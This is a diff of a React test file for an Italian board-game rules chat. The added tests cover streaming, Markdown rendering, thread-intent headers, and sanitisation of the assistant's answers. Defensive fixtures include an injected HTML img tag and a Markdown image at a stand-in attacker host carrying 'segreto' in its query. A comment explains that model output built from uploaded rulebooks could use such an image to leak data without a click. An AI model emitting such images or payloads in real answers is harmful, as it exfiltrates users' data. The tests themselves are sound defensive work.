@@ -1,4 +1,4 @@
-import { render, screen, fireEvent, waitFor } from '@testing-library/react';
+import { render, screen, fireEvent, waitFor, within } from '@testing-library/react';
 import { describe, it, expect, vi, beforeEach } from 'vitest';
 
 // Mock CitationPdfTab to avoid cascading imports of react-pdf + api.knowledgeBase
@@ -82,6 +82,32 @@ describe('GameChatTab', () => {
     expect(screen.getByText('q?')).toBeInTheDocument();
     expect(screen.getByRole('button', { name: /p\. ?12/ })).toBeInTheDocument();
     expect(screen.getByRole('status')).toHaveAttribute('data-tier', 'alta');
+  });
+
+  it('keeps the question box disabled while the answer streams, and frees it at the end', async () => {
+    // #5062: the E2E spec of the streaming (agent/chat-streaming.spec.ts) is gone with the routes it used; this is
+    // the one behaviour of it no other test asserted on the game chat.
+    let finish!: () => void;
+    const finished = new Promise<void>(resolve => {
+      finish = resolve;
+    });
+    async function* gatedStream() {
+      yield { type: 7, data: 'Sì, ' };
+      await finished;
+      yield { type: 4, data: { confidence: 0.92, Citations: [] } };
+    }
+    vi.mocked(qaStream).mockReturnValueOnce(gatedStream() as any);
+    render(<GameChatTab gameId="wingspan" />);
+    fireEvent.change(screen.getByRole('textbox'), { target: { value: 'q?' } });
+    fireEvent.click(screen.getByRole('button', { name: /invia/i }));
+
+    // The answer is shown once it is complete: while the stream waits, the box stays disabled.
+    await waitFor(() => expect(screen.getByRole('textbox')).toBeDisabled());
+    expect(screen.queryByText(/Sì,/)).not.toBeInTheDocument();
+
+    finish();
+    await waitFor(() => expect(screen.getByText(/Sì,/)).toBeInTheDocument());
+    expect(screen.getByRole('textbox')).toBeEnabled();
   });
 
   it('low confidence path: shows disclaimer + bassa badge', async () => {
@@ -377,6 +403,166 @@ describe('GameChatTab', () => {
       } finally {
         process.off('unhandledRejection', unhandled);
       }
+    });
+  });
+
+  // #4988: il Tutor risponde in Markdown, e la bolla lo mostrava come testo (asterischi letterali,
+  // elenco schiacciato in un paragrafo).
+  describe('Markdown nelle risposte', () => {
+    function answer(text: string) {
+      return mockStream([
+        { type: 7, data: text },
+        { type: 4, data: { confidence: 0.92, Citations: [sampleCitation] } },
+      ]);
+    }
+
+    function send(question: string) {
+      fireEvent.change(screen.getByRole('textbox'), { target: { value: question } });
+      fireEvent.click(screen.getByRole('button', { name: /invia/i }));
+    }
+
+    function agentBubble(): HTMLElement {
+      const bubble = screen
+        .getAllByTestId('chat-bubble')
+        .find(b => b.getAttribute('data-role') === 'agent');
+      if (!bubble) throw new Error('no agent bubble');
+      return bubble;
+    }
+
+    it('rende grassetto ed elenco nella risposta del Tutor', async () => {
+      vi.mocked(qaStream).mockReturnValueOnce(
+        answer(
+          '- Prendi **tutti** i cammelli.\n- Non puoi prendere merci e cammelli insieme.'
+        ) as any
+      );
+      render(<GameChatTab gameId="jaipur" />);
+      send('quanti cammelli?');
+
+      await waitFor(() => expect(agentBubble().querySelector('strong')).not.toBeNull());
+      const bubble = agentBubble();
+      expect(bubble.querySelector('strong')).toHaveTextContent('tutti');
+      expect(bubble.querySelectorAll('li')).toHaveLength(2);
+      expect(bubble).not.toHaveTextContent('**');
+    });
+
+    it('lascia il messaggio dell’utente come testo semplice', async () => {
+      vi.mocked(qaStream).mockReturnValueOnce(answer('ok') as any);
+      render(<GameChatTab gameId="jaipur" />);
+      send('posso **pescare** due volte?');
+
+      const userBubble = await screen.findByText('posso **pescare** due volte?');
+      expect(userBubble.closest('[data-role="user"]')?.querySelector('strong')).toBeNull();
+    });
+
+    it('non interpreta l’HTML nella risposta del Tutor', async () => {
+      vi.mocked(qaStream).mockReturnValueOnce(
+        answer('Vedi <img src="x" alt="iniettata"> la pagina 3.') as any
+      );
+      render(<GameChatTab gameId="jaipur" />);
+      send('pagina?');
+
+      await waitFor(() => expect(agentBubble()).toHaveTextContent(/la pagina 3/));
+      expect(agentBubble().querySelector('img')).toBeNull();
+    });
+
+    // The answer is model output fed by user-uploaded rulebooks: a Markdown image would make the
+    // browser request any https URL the text names, with no click (img-src allows https:).
+    it('non carica le immagini Markdown della risposta: ne mostra solo il testo alternativo', async () => {
+      vi.mocked(qaStream).mockReturnValueOnce(
+        answer('Vedi ![schema del mercato](https://evil.example/x.png?q=segreto) qui.') as any
+      );
+      render(<GameChatTab gameId="jaipur" />);
+      send('schema?');
+
+      await waitFor(() => expect(agentBubble()).toHaveTextContent(/schema del mercato/));
+      expect(agentBubble().querySelector('img')).toBeNull();
+    });
+
+    it('apre i link della risposta senza referrer né opener', async () => {
+      vi.mocked(qaStream).mockReturnValueOnce(
+        answer('Il [regolamento](https://example.com/jaipur.pdf) lo spiega.') as any
+      );
+      render(<GameChatTab gameId="jaipur" />);
+      send('dove?');
+
+      await waitFor(() => expect(agentBubble().querySelector('a')).not.toBeNull());
+      const link = agentBubble().querySelector('a')!;
+      expect(link.getAttribute('rel')?.split(' ')).toEqual(
+        expect.arrayContaining(['noopener', 'noreferrer', 'nofollow'])
+      );
+      expect(link).toHaveAttribute('target', '_blank');
+    });
+  });
+
+  // #4999 (ADR-098 §5): il game-chat mostra l'intento del thread, in sola lettura. Prima aveva un suo
+  // «agente» tutor/arbitro che viveva solo nel client: l'intestazione diceva «Tutor» qualunque fosse
+  // l'intento con cui il server rispondeva, e «Arbitro» cambiava l'etichetta e nient'altro.
+  describe('intento del thread (#4999)', () => {
+    function threadWith(agentType: string | null) {
+      return {
+        id: 'thread-1',
+        gameId: 'wingspan',
+        agentId: null,
+        agentType,
+        title: 'Test',
+        createdAt: '2026-05-10T00:00:00Z',
+        lastMessageAt: '2026-05-10T10:00:00Z',
+        messageCount: 1,
+        messages: [
+          { content: 'domanda di prima', role: 'user', timestamp: '2026-05-10T10:00:00Z' },
+        ],
+      };
+    }
+
+    async function renderHydrated(threads: unknown[]) {
+      vi.mocked(api.chat.getThreadsByGame).mockResolvedValueOnce(threads as any);
+      render(<GameChatTab gameId="wingspan" />);
+      await waitFor(() => expect(screen.queryAllByTestId('chat-bubble-skeleton')).toHaveLength(0));
+      return screen.getByTestId('game-chat-header');
+    }
+
+    it('su un thread «secca» l intestazione dice «Risposta secca», e niente permette di cambiarlo', async () => {
+      const header = await renderHydrated([threadWith('secca')]);
+
+      expect(header).toHaveTextContent('Risposta secca');
+      expect(header).not.toHaveTextContent(/tutor/i);
+      expect(within(header).queryAllByRole('button')).toHaveLength(0);
+      expect(screen.queryByText(/arbitro/i)).not.toBeInTheDocument();
+      expect(screen.queryByRole('group', { name: /agente|intento/i })).not.toBeInTheDocument();
+    });
+
+    it('senza thread l intestazione dice «Auto»', async () => {
+      const header = await renderHydrated([]);
+
+      expect(header).toHaveTextContent('Auto');
+      expect(header).not.toHaveTextContent(/tutor/i);
+    });
+
+    it('un intento ritirato salvato sul thread si legge «Auto», come lo legge il server', async () => {
+      const header = await renderHydrated([threadWith('arbitro')]);
+
+      expect(header).toHaveTextContent('Auto');
+      expect(screen.queryByText(/arbitro/i)).not.toBeInTheDocument();
+    });
+
+    it('il nome dell assistente non dipende dall intento: né «Tutor» né «Arbitro»', async () => {
+      const header = await renderHydrated([threadWith('tutor')]);
+      expect(header).toHaveTextContent('Tutor');
+
+      expect(screen.getByRole('textbox')).not.toHaveAttribute(
+        'placeholder',
+        expect.stringMatching(/tutor|arbitro/i)
+      );
+      vi.mocked(qaStream).mockReturnValueOnce(mockStream(happyEvents) as any);
+      fireEvent.change(screen.getByRole('textbox'), { target: { value: 'q?' } });
+      fireEvent.click(screen.getByRole('button', { name: /invia/i }));
+      await waitFor(() => expect(screen.getByText(/Sì, ogni potere/)).toBeInTheDocument());
+
+      const answer = screen
+        .getAllByTestId('chat-bubble')
+        .find(b => b.getAttribute('data-role') === 'agent')!;
+      expect(within(answer).getByText('Assistente')).toBeInTheDocument();
+      expect(answer).not.toHaveTextContent(/tutor|arbitro/i);
     });
   });
 });
